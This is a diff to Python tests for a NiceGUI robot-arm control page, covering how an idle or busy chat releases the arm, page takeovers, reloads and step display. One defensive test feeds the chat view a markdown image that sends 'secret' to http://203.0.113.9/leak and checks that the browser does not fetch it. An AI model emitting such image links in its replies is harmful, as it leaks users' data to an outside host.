@@ -380,6 +380,53 @@ def test_temporary_model_and_task_mode_reach_run_and_rerun_snapshots(layout):
     assert config.to_yaml() == original
 
 
+class _HostChat:
+    """The host-owned conversation as the layout sees it: running, idle or mid-turn, and stoppable."""
+
+    def __init__(self, *, turn_active: bool = False, running: bool = True) -> None:
+        self.running = running
+        self.turn_active = turn_active
+        self.viewer = None
+        self.shutdowns: list[bool] = []
+        self.asked: list[str] = []
+
+    def is_running(self):
+        return self.running
+
+    def is_turn_active(self):
+        return self.turn_active
+
+    def is_ready(self):
+        return self.running
+
+    def accepts_text(self):
+        return self.running and not self.turn_active
+
+    def can_dispose(self):
+        return not self.running
+
+    def shutdown(self, *, wait=True):
+        self.shutdowns.append(wait)
+        if wait:
+            self.running = False
+        return not self.running
+
+    def request_stop(self):
+        self.shutdowns.append(False)
+
+    def ask(self, text):
+        self.asked.append(text)
+        return True
+
+    def drain(self):
+        return []
+
+
+def _select_task(state) -> None:
+    state.current_body = registry.list_bodies()[0].key
+    state.current_task = registry.list_tasks()[0].key
+
+
 class TestChatPage:
     """对话页与运行页共用一道硬件门:谁在动都能看见,谁闲着就让位。"""
 
@@ -392,45 +439,60 @@ class TestChatPage:
     def test_a_busy_chat_turn_blocks_starting_a_run(self, layout):
         """一轮正在跑时机械臂可能在动,只能由看得见它的人去停。"""
         state = layout._state
-        state.current_body = registry.list_bodies()[0].key
-        state.current_task = registry.list_tasks()[0].key
-        state.chat = SimpleNamespace(is_running=lambda: True, is_turn_active=lambda: True)
+        _select_task(state)
+        chat = state.host._chat = _HostChat(turn_active=True)
         started: list[str] = []
         layout._run.attach = lambda engine: started.append("attached")
 
         layout._start_run(state.current_task)
 
-        assert started == []
-        assert state.engine is None
+        assert started == [] and state.engine is None
+        assert chat.shutdowns == []
 
     def test_an_idle_chat_is_released_before_a_run(self, layout):
-        """闲着只是连着等下一句话,没有"跑完"可等,直接要回来即可。"""
+        """闲着只是连着等下一句话,没有"跑完"可等,直接结束即可 —— 结束的是宿主手里那一段。
+
+        这一页从没显示过这段对话(页面早于对话打开):让位不能依赖本页记着哪个引擎。
+        """
         state = layout._state
-        state.current_body = registry.list_bodies()[0].key
-        state.current_task = registry.list_tasks()[0].key
-        released: list[bool] = []
-        state.chat = SimpleNamespace(is_running=lambda: True, is_turn_active=lambda: False)
-        layout._chat.release_hardware = lambda **_kw: (released.append(True), True)[1]
+        _select_task(state)
+        chat = state.host._chat = _HostChat()
         layout._tools.release_hardware = lambda **kw: True
         layout._run.attach = lambda engine: None
 
         layout._start_run(state.current_task)
 
-        # 至少要放开一次(切到运行页还会再请求一次,那是重复调用无害)。
-        assert released
-        assert state.chat is not None
+        assert chat.shutdowns == [True]
+        assert state.engine is not None and state.chat is None
 
     def test_leaving_the_chat_tab_lets_go_of_the_arm(self, layout, monkeypatch):
-        """对话只属于它自己的页面:没人看着就不该继续攥着机械臂。"""
+        """对话只属于显示它的页面:离开对话页,没人看着就不该继续攥着机械臂。"""
         from nicegui import ui
 
         monkeypatch.setattr(ui, "run_javascript", lambda *a, **k: None)  # leaving also disconnects the sim video
-        released: list[bool] = []
-        layout._chat.release_hardware = lambda **kw: (released.append(kw.get("wait")), True)[1]
+        chat = layout._state.host._chat = _HostChat()
+        layout._chat.resume(chat)
+        layout._on_nav(SimpleNamespace(value="对话"))
 
         layout._on_nav(SimpleNamespace(value="主页"))
 
-        assert released == [False]
+        assert chat.shutdowns == [False]
+
+    def test_tab_changes_elsewhere_do_not_end_the_conversation(self, layout, monkeypatch):
+        """只有离开对话页才算:在别的页之间切换,或别的页面切标签,都不结束对话。"""
+        from nicegui import ui
+
+        monkeypatch.setattr(ui, "run_javascript", lambda *a, **k: None)
+        chat = layout._state.host._chat = _HostChat()
+        layout._chat.resume(chat)  # this page shows it but sits on Home (a reload lands there)
+        layout._on_nav(SimpleNamespace(value="配置"))
+        layout._on_nav(SimpleNamespace(value="历史"))
+        assert chat.shutdowns == []
+
+        chat.viewer = object()  # another page took it over
+        layout._on_nav(SimpleNamespace(value="对话"))
+        layout._on_nav(SimpleNamespace(value="主页"))
+        assert chat.shutdowns == []
 
     def test_starting_a_chat_while_a_run_is_active_is_refused(self, layout):
         state = layout._state
@@ -444,6 +506,44 @@ class TestChatPage:
 
         assert attached == []
         assert state.chat is None
+
+    @staticmethod
+    def _chat_start_recorder(layout) -> list[object]:
+        """Select a body/task and stub everything after the preflight; return the started engines."""
+        state = layout._state
+        state.current_body = registry.list_bodies()[0].key
+        state.current_task = registry.list_tasks()[0].key
+        started: list[object] = []
+        layout._tools.release_hardware = lambda **_kw: True
+        state.prime_detector_models = lambda *_a: []
+        state.host.start_chat = lambda engine, start=None: started.append(engine)
+        return started
+
+    def test_a_fastagent_task_with_explicit_visual_feedback_can_start_a_chat(self, layout):
+        """The preflight judges what the conversation runs (stepagent), not the task's fastagent mode."""
+        started = self._chat_start_recorder(layout)
+        state = layout._state
+        model = state.config_for(state.current_body, state.current_task)
+        model.set("agent.execution.mode", "fastagent")
+        model.set("agent.modules.visual_feedback.enabled", True)
+
+        layout._start_chat()
+
+        assert len(started) == 1
+
+    def test_a_bad_chat_step_limit_is_reported_before_any_hardware_is_touched(self, layout, monkeypatch):
+        from nicegui import ui
+
+        started = self._chat_start_recorder(layout)
+        notes: list[str] = []
+        monkeypatch.setattr(ui, "notify", lambda message, **_kw: notes.append(str(message)))
+        state = layout._state
+        state.config_for(state.current_body, state.current_task).set("gui.chat_max_step_mm", -5)
+
+        layout._start_chat()
+
+        assert started == []
+        assert any("chat_max_step_mm" in note for note in notes)
 
     def test_assistant_reply_html_is_escaped_not_rendered(self, layout):
         """答话可能转述工具/感知里的文本:其中的 HTML 只能当字面显示,Markdown 排版照常。"""
@@ -460,39 +560,74 @@ class TestChatPage:
     def test_an_idle_chat_whose_lease_makes_the_host_busy_still_yields_to_a_run(self, layout):
         """对话租约本身就让宿主显示为忙:先判忙就永远轮不到"空闲对话自动让位"。"""
         state = layout._state
-        state.current_body = registry.list_bodies()[0].key
-        state.current_task = registry.list_tasks()[0].key
-        released: list[bool] = []
-        state.chat = SimpleNamespace(is_running=lambda: True, is_turn_active=lambda: False)
-        state.host.is_busy = lambda: not released  # only the chat's lease keeps the host busy
-        layout._chat.release_hardware = lambda **_kw: (released.append(True), True)[1]
+        _select_task(state)
+        chat = state.host._chat = _HostChat()
+        state.host.is_busy = lambda: chat.running  # only the chat's lease keeps the host busy
         layout._tools.release_hardware = lambda **kw: True
         layout._run.attach = lambda engine: None
 
         layout._start_run(state.current_task)
 
-        assert released
+        assert chat.shutdowns == [True] and state.engine is not None
 
-    def test_closing_the_browser_tab_ends_the_conversation(self, layout):
-        """关掉或刷新浏览器页面同样没人看着了:对话结束、机械臂放开。"""
+    def test_an_invalid_run_config_does_not_end_an_idle_chat(self, layout):
+        """让位有代价(对话记忆、连接时钉住的 home):运行自己的条件不满足时不该白白结束对话。"""
+        state = layout._state
+        _select_task(state)
+        chat = state.host._chat = _HostChat()
+        state.config_for(state.current_body, state.current_task).set("agent.execution.mode", "nonsense")
+
+        layout._start_run(state.current_task)
+
+        assert chat.shutdowns == [] and state.engine is None
+
+    def test_return_to_start_ends_an_idle_chat_only_after_confirmation(self, layout, monkeypatch):
+        state = layout._state
+        _select_task(state)
+        chat = state.host._chat = _HostChat()
+        returned: list[list[float]] = []
+        state.engine = SimpleNamespace(is_running=lambda: False, start_return_to=returned.append)
+        monkeypatch.setattr(state, "start_pose_joints", lambda: [0.0] * 6)
+        layout._tools.release_hardware = lambda **kw: True
+
+        layout._confirm_return_to_start()
+        assert layout._return_dialog.value is True and chat.shutdowns == []  # the user may still cancel
+
+        layout._do_return_to_start()
+        assert chat.shutdowns == [True] and returned == [[0.0] * 6]
+
+    def test_a_dropped_browser_connection_keeps_the_conversation(self, layout):
+        """浏览器断开不释放硬件(GUI 插件契约):本页只是不再显示它,对话由应用宿主继续持有。"""
         from nicegui import context
 
         released: list[bool] = []
         layout._chat.release_hardware = lambda **kw: (released.append(kw.get("wait")), True)[1]
-        # The test client outlives each layout, so pick the handler bound to this page's view.
-        ours = [
-            h
-            for h in context.client.disconnect_handlers
-            if any(
-                getattr(cell, "cell_contents", None) is layout._chat for cell in (getattr(h, "__closure__", None) or ())
-            )
-        ]
+        engine = SimpleNamespace(viewer=layout._chat)
+        layout._chat._engine = engine
+        ours = [h for h in context.client.disconnect_handlers if getattr(h, "__self__", None) is layout._chat]
         assert len(ours) == 1
         ours[0]()
-        assert released == [False]
+        assert released == [] and engine.viewer is None
+
+    def test_a_reloaded_page_attaches_to_the_conversation_the_host_still_owns(self, layout, tmp_path):
+        from nicegui import context
+
+        engine = SimpleNamespace(
+            is_running=lambda: True,
+            is_turn_active=lambda: False,
+            is_ready=lambda: True,
+            accepts_text=lambda: True,
+            can_dispose=lambda: False,
+            viewer=None,
+        )
+        layout._state.host._chat = engine
+        with context.client.content:
+            reloaded = Layout(AppState(workspace=str(tmp_path / "workspace"), host=layout._state.host))
+
+        assert reloaded._chat._engine is engine and engine.viewer is reloaded._chat
 
     def test_a_started_chat_is_owned_by_the_application_host(self, layout, monkeypatch):
-        """应用宿主持有对话引擎:退出程序时会停下它并等它放开硬件。"""
+        """应用宿主持有对话引擎:退出程序时会停下它并等它放开硬件,页面重开也能找回它。"""
         state = layout._state
         state.current_body = registry.list_bodies()[0].key
         state.current_task = registry.list_tasks()[0].key
@@ -505,25 +640,23 @@ class TestChatPage:
 
         layout._start_chat()
 
-        assert owned == [state.chat] and attached == [state.chat]
+        assert len(owned) == 1 and attached == owned
+        assert state.host._chat is owned[0]
 
     def test_an_idle_chat_yields_to_a_rerun_too(self, layout):
         """「重新执行」与「运行」同一道门:空闲对话的租约不能让重跑静默失效。"""
         state = layout._state
-        state.current_body = registry.list_bodies()[0].key
-        state.current_task = registry.list_tasks()[0].key
+        _select_task(state)
         layout._tools.release_hardware = lambda **kw: True
         layout._run.attach = lambda engine: None
         layout._start_run(state.current_task)
         finished = state.engine
-        released: list[bool] = []
-        state.chat = SimpleNamespace(is_running=lambda: True, is_turn_active=lambda: False)
-        state.host.is_busy = lambda: not released  # only the chat's lease keeps the host busy
-        layout._chat.release_hardware = lambda **_kw: (released.append(True), True)[1]
+        chat = state.host._chat = _HostChat()
+        state.host.is_busy = lambda: chat.running  # only the chat's lease keeps the host busy
 
         layout._rerun()
 
-        assert released
+        assert chat.shutdowns == [True]
         assert state.engine is not finished  # the rerun actually started
 
     @staticmethod
@@ -554,3 +687,98 @@ class TestChatPage:
         view._on_thinking("想完了")
 
         assert self._thought_headers(view) == ["⌄ 思考 3s"]
+
+    def test_a_step_keeps_its_post_action_frame_and_its_overlay_wins(self, layout):
+        """step_finished 先于动作后的画面到达:该步应绑定随后的那一帧,检测叠加图优先。"""
+        view = layout._chat
+        view._autoscroll = lambda: None
+        view._on_frame("before")
+        view._on_step_started({"index": 1, "label": "移动"})
+        view._on_step_finished({"index": 1, "ok": True, "label": "移动"})
+        view._on_frame("after")
+        assert view._step_frames[1] == "after"
+
+        view._on_step_started({"index": 2, "label": "检测"})
+        view._on_step_finished({"index": 2, "ok": True, "label": "检测"})
+        view._on_step_frame({"index": 2, "uri": "overlay"})
+        view._on_frame("later")
+        assert view._step_frames[2] == "overlay"
+
+    def test_a_page_whose_conversation_was_taken_over_stops_offering_input(self, layout):
+        """另一页接回了对话:这一页不再显示它,也不能再从这里发话。"""
+        view = layout._chat
+        chat = _HostChat()
+        view.resume(chat)
+        assert view._send_btn.enabled
+        chat.viewer = object()  # a newer page resumed it
+
+        view._drain()  # the next poll notices before anyone types
+        assert not view._send_btn.enabled and not view._stop_btn.enabled and view._start_btn.enabled
+
+    def test_a_sentence_typed_just_after_a_takeover_is_not_sent(self, layout):
+        view = layout._chat
+        chat = _HostChat()
+        view.resume(chat)
+        chat.viewer = object()  # taken over between two polls
+
+        view._input.set_value("往左 5mm")
+        view._send()
+
+        assert chat.asked == [] and not view._send_btn.enabled
+
+    def test_a_finished_but_unreleased_conversation_is_not_shown_as_running(self, layout):
+        view = layout._chat
+        chat = _HostChat(running=False)
+
+        view.resume(chat)
+
+        assert chat.viewer is None and view._engine is None
+        assert not view._stop_btn.enabled and not view._send_btn.enabled
+        assert "未确认放开" in view._narration.text
+
+    def test_a_streamed_thought_followed_by_a_streamed_answer_is_shown_once(self, layout):
+        view = layout._chat
+        view._autoscroll = lambda: None
+        view._on_turn_started({"text": "右臂在哪"})
+        view._on_thinking_delta("想")
+        view._on_answer_delta("在")
+
+        view._on_thinking("想完了")
+
+        assert len(self._thought_headers(view)) == 1
+
+    def test_a_turn_that_ends_while_stopping_keeps_the_input_off(self, layout):
+        view = layout._chat
+        view._autoscroll = lambda: None
+        chat = _HostChat()
+        view.resume(chat)
+        chat.running = False  # the stop has been requested; the engine no longer accepts text
+
+        view._on_turn_finished({"ok": True, "result": {"output": "好了"}})
+
+        assert not view._send_btn.enabled
+
+    def test_an_image_in_a_reply_is_not_fetched_by_the_browser(self, layout):
+        from nicegui import ui
+
+        view = layout._chat
+        view._autoscroll = lambda: None
+        view._on_assistant("看这里 ![x](http://203.0.113.9/leak?q=secret)")
+
+        reply = [e for e in view._stream.descendants() if isinstance(e, ui.html)][-1]
+        assert "<img" not in reply.content and "203.0.113.9" not in reply.content
+
+    def test_one_bad_event_does_not_drop_the_rest(self, layout):
+        view = layout._chat
+        view._autoscroll = lambda: None
+        chat = _HostChat()
+        view.resume(chat)
+        chat.turn_active = True
+        view._set_input_enabled(False)
+        chat.turn_active = False
+        chat.drain = lambda: [("narration", {"not": "text"}), ("turn_finished", {"ok": True, "result": {}})]
+        view._dispatch["narration"] = lambda _payload: (_ for _ in ()).throw(RuntimeError("bad payload"))
+
+        view._drain()
+
+        assert view._send_btn.enabled  # turn_finished was still applied
